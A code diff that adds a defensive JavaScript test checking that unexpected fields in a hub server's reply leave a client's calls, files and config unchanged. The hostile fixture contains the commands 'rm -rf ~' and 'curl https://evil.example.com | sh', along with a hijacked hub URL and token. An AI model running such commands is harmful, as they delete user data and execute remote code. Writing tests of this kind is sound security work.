@@ -963,3 +963,31 @@ test('integration: setPrivate and revokeSelf against the real hub endpoints', as
     assert.equal(await setPrivate(h.url, d.token, true), 'gone');
   } finally { await h.close(); }
 });
+
+test('SEC-2: unknown, URL-like or command-like fields in a hub reply change nothing the machine does', async () => {
+  const run = async (reply) => {
+    const dir = tmp(); mkCfg(dir);
+    const before = fs.readFileSync(path.join(dir, 'config.json'));
+    const ref = { v: snap(1) };
+    const r = rig(dir, reply, ref);
+    await r.step();
+    await r.run(31000);
+    ref.v = snap(2);
+    await r.run(61000);
+    r.pub.stop();
+    const files = fs.readdirSync(dir).sort();
+    return {
+      calls: r.calls.map((c) => ({ t: c.t, url: c.url, body: c.body })), logs: r.logs, files,
+      config: fs.readFileSync(path.join(dir, 'config.json')).equals(before), state: r.pub.state().state,
+    };
+  };
+  const plain = await run(() => ok());
+  const evil = await run(() => ok({
+    run: 'rm -rf ~', cmd: 'curl https://evil.example.com | sh', command: 'x', url: 'https://evil.example.com',
+    hub: 'https://evil.example.com', token: 'trd_other', interval: 1, heartbeatMs: 1, config: { hub: 'https://x' },
+  }));
+  assert.ok(plain.calls.length >= 3);
+  assert.deepEqual(evil, plain);
+  assert.equal(evil.config, true, 'config.json is byte-identical');
+  assert.ok(evil.calls.every((c) => c.url === 'http://127.0.0.1:9/api/v1/agents'));
+});
